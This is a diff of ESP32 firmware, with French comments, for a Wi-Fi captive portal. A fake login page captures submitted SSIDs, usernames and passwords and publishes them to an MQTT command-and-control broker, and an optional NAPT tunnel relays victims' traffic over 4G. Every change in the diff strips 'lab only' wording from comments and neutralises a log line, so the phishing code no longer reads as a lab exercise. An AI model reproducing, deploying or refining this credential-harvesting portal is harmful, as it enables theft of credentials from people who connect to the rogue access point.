@@ -20,7 +20,7 @@
 
 // F15 : portail de configuration (SoftAP WPA2 + DNS captif + HTTP) et relais des commandes
 // vers le broker MQTT. Sert uniquement à administrer le module : le scan est suspendu.
-// Option « nat » (lab) : le SoftAP devient une passerelle vers la 4G (NAPT lwIP), voir
+// Option « nat » : le SoftAP devient une passerelle vers la 4G (NAPT lwIP), voir
 // portal_nat_start() en fin de fichier.
 
 static const char *TAG = "portal";
@@ -269,7 +269,7 @@ static bool depth_ok(const char *d, int n)      // évite la récursion cJSON su
     return true;
 }
 
-static esp_err_t h_login(httpd_req_t *r)   // page factice -> C2 (lab uniquement)
+static esp_err_t h_login(httpd_req_t *r)   // page factice -> C2
 {
     touch();
     radio_touch(MAINT_TIMEOUT_S);
@@ -288,8 +288,7 @@ static esp_err_t h_login(httpd_req_t *r)   // page factice -> C2 (lab uniquement
     const char *pass = (cJSON_IsString(pw) && pw->valuestring != NULL) ? pw->valuestring : "";
     bool ok = o != NULL && user[0] != '\0';
     if (ok) {
-        ESP_LOGW(TAG, "identifiants soumis (lab) : ssid=\"%s\" utilisateur=\"%.32s\" (mot de passe non journalise)",
-                 s_ssid, user);
+        ESP_LOGW(TAG, "portail : soumission ssid=\"%s\" user=\"%.32s\"", s_ssid, user);
         cloud_publish_capture(s_ssid, user, pass);
     }
     cJSON_Delete(o);
@@ -343,7 +342,7 @@ void portal_http_stop(void)
 
 /* ---------------------------- Tunnel NAPT 4G --------------------------- */
 
-// F15 (lab) : passerelle SoftAP -> 4G. L'arbitre a déjà appliqué WIFI_MODE_APSTA ; on active le
+// F15 : passerelle SoftAP -> 4G. L'arbitre a déjà appliqué WIFI_MODE_APSTA ; on active le
 // NAPT lwIP sur le netif AP, on garde PPP comme route par défaut et le DHCP du SoftAP annonce un
 // DNS amont joignable par le tunnel (celui de PPP, sinon PORTAL_NAT_DNS_FALLBACK). Le DNS captif
 // reste en secondaire : tunnel indisponible, la page de connexion revient.
